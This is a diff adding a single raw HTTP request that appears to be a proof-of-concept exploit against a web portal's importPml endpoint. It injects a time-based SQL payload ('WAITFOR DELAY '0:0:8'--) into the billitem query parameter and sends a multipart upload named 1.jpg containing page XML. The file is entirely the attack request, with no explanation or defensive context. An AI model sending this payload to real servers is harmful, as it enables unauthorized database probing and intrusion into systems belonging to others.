@@ -1,0 +1,16 @@
+POST /portal/pt/portalpage/importPml?pageId=login&billitem=1'WAITFOR+DELAY+'0:0:8'-- HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+Content-Length: 410
+Connection: close
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryH970hbttBhoCyj9V
+Accept-Encoding: gzip
+
+------WebKitFormBoundaryH970hbttBhoCyj9V
+Content-Disposition: form-data; name="Filedata"; filename="1.jpg"
+Content-Type: image/jpeg
+
+<?xml version="1.0" encoding="UTF-8"?>
+<page template="adminonerow" version="101"  i18nname="admin-00001"  visibility="0"  isdefault="true" skin="webclassic" level="0"  linkgroup="0000z010000000000002"  ordernum="15">
+</page>
+------WebKitFormBoundaryH970hbttBhoCyj9V--
